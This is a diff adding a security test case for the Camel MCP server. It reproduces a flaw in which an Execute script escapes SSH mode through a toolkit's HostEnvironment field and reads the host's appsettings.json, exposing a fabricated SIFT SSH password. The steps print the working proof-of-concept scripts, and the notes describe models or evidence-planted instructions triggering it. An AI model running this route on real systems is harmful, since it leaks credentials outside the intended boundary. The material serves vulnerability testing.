@@ -1,0 +1,95 @@
+# Matrix case P4148-001: in SSH mode every tool runs on the remote SIFT
+# host, but each toolkit bound in an Execute script has the public field
+# auditEnvironment (Toolkit.cs 523), whose HostEnvironment
+# (AuditEnvironment.cs 121) is a LocalEnvironment that runs commands with
+# bash on the machine Camel itself runs on (LocalEnvironment.cs 75-98). An
+# Execute script can so read Camel's appsettings.json, where the README has
+# the analyst put the SIFT login (appsettings.json 2-8), and log it into the
+# response (MCPServer.cs 236-293).
+# Here the SIFT host is OpenSSH in the same container (variant
+# camel-63f4cb2-ssh) on 127.0.0.1:2222 with the user sansforensics and a
+# made-up password; Camel runs as root (run_as) and its appsettings.json is
+# readable by root only, standing for a file that is on the analyst's
+# machine and not on the SIFT host. whoami through the two environments
+# shows which machine each one is.
+case_id: P4148-001
+problem: P4148
+server: camel
+variant: camel-63f4cb2-ssh
+commit: 63f4cb2e26a2469a35f847bee607516cf6184e91
+display: secret
+level: mcp
+run_as: root
+realism: possible
+realism_ko: "README는 SSH 모드에서 SIFT 로그인 정보를 appsettings.json에 적으라고 안내한다. 모델이 이 스크립트를 쓸 이유는 보통 없지만, 증거에 심긴 지시를 따르거나 환경을 살피다 툴킷 필드를 따라가면 닿는다."
+coverage: full
+summary: In SSH mode, an Execute script that goes through a bound toolkit's auditEnvironment.HostEnvironment runs commands on the machine Camel runs on instead of the SIFT host, and reading Camel's appsettings.json that way returns the SIFT SSH password in the response; the same file is not readable over SSH.
+summary_ko: "SSH 모드에서 Execute 스크립트가 툴킷의 `auditEnvironment.HostEnvironment`를 쓰면 SIFT가 아니라 Camel이 도는 컴퓨터에서 명령이 돈다. 그렇게 appsettings.json을 읽으면 SIFT의 SSH 비밀번호가 응답에 그대로 나온다."
+symptom_ko: "툴킷의 공개 필드로 `HostEnvironment`에 닿는다. 이 환경에서 `whoami`는 Camel 프로세스 사용자(root)를, SSH 환경은 sansforensics를 낸다. `HostEnvironment`로 appsettings.json을 읽자 `\"Password\": \"Wint3r-Harbor-77\"`이 응답에 실렸다. 같은 파일을 SSH로 읽으면 권한 오류다."
+expected_ko: "스크립트에 넘기는 툴킷은 SIFT 쪽 실행만 열어 두고, Camel 호스트의 실행 환경과 설정 파일에는 닿지 못하게 해야 한다."
+impact_ko: "모델이나 증거에 심긴 지시가 SIFT 호스트의 SSH 비밀번호를 모델 문맥으로 가져올 수 있다. 그 비밀번호는 보고서나 다른 응답으로 옮겨 갈 수 있다."
+setup_ko: "분석가 PC에서 Camel을 SSH 모드로 띄우고, README대로 appsettings.json에 SIFT 주소와 계정, 비밀번호를 적었다. SIFT 호스트는 같은 컨테이너의 OpenSSH로 대신했다. 비밀번호는 지어낸 값이다."
+server_command: "/opt/dotnet9/dotnet /opt/camel/src/Camel.CLI/bin/Release/net9.0/Camel.CLI.dll server --ssh --case-dir ${DB_DIR}"
+setup:
+  - "useradd -m -s /bin/bash sansforensics && echo 'sansforensics:Wint3r-Harbor-77' | chpasswd"
+  - "mkdir -p /run/sshd && ssh-keygen -q -t ed25519 -N '' -f ${STUBS}/sift_host_key"
+  - "python3 ${STUBS}/configure.py /opt/camel/src/Camel.CLI/bin/Release/net9.0/appsettings.json && chmod 600 /opt/camel/src/Camel.CLI/bin/Release/net9.0/appsettings.json"
+stubs:
+  - name: sshd_config
+    text: |
+      # The SIFT workstation stand-in: OpenSSH on 127.0.0.1:2222, password login.
+      Port 2222
+      ListenAddress 127.0.0.1
+      HostKey ${STUBS}/sift_host_key
+      PasswordAuthentication yes
+      KbdInteractiveAuthentication no
+      UsePAM no
+      PermitRootLogin no
+      PidFile ${TMP}/sshd.pid
+      Subsystem sftp internal-sftp
+  - name: configure.py
+    text: |
+      # The analyst's step 2 of Camel's README: set the SIFT environment and its
+      # SSH login in appsettings.json (here the stand-in on 127.0.0.1:2222).
+      import json, sys
+      p = sys.argv[1]
+      c = json.load(open(p, encoding="utf-8-sig"))
+      c["SIFT"].update({"Environment": "Ssh", "Host": "127.0.0.1", "Port": 2222,
+                        "User": "sansforensics", "Password": "Wint3r-Harbor-77"})
+      json.dump(c, open(p, "w"), indent=2)
+services:
+  - name: sshd
+    text: |
+      #!/bin/sh
+      exec /usr/sbin/sshd -D -e -f ${STUBS}/sshd_config
+    ready_port: 2222
+steps:
+  - tool: Execute
+    note_ko: "두 실행 환경이 각각 어느 사용자로 도는지 본다"
+    args:
+      script: |
+        const env = UnixToolsToolkit.auditEnvironment;
+        log("ssh-env user=" + env.Execute("whoami", "").StdOut);
+        log("host-env user=" + env.HostEnvironment.Execute("whoami", "").StdOut);
+  - tool: Execute
+    note_ko: "결함 호출: Camel의 appsettings.json을 SSH와 HostEnvironment로 각각 읽는다"
+    args:
+      script: |
+        const f = "/opt/camel/src/Camel.CLI/bin/Release/net9.0/appsettings.json";
+        const r = UnixToolsToolkit.auditEnvironment.Execute("cat", f);
+        log("over ssh: " + r.StdOut + r.StdErr);
+        const h = UnixToolsToolkit.auditEnvironment.HostEnvironment.Execute("cat", f);
+        log("host: " + h.StdOut.substring(0, 300));
+expect:
+  - step: 1
+    note_ko: "SSH 환경은 SIFT 계정으로 돈다"
+    contains: "ssh-env user=sansforensics"
+  - step: 1
+    note_ko: "HostEnvironment는 Camel 프로세스 사용자로 돈다"
+    contains: "host-env user=root"
+  - step: 2
+    note_ko: "SSH로는 이 파일을 읽지 못한다"
+    contains: "over ssh: cat: /opt/camel/src/Camel.CLI/bin/Release/net9.0/appsettings.json: Permission denied"
+  - step: 2
+    note_ko: "HostEnvironment로 읽은 SSH 비밀번호가 응답에 있다"
+    regex: 'host: \{[\s\S]*"User": "sansforensics",\s*"Password": "Wint3r-Harbor-77"'
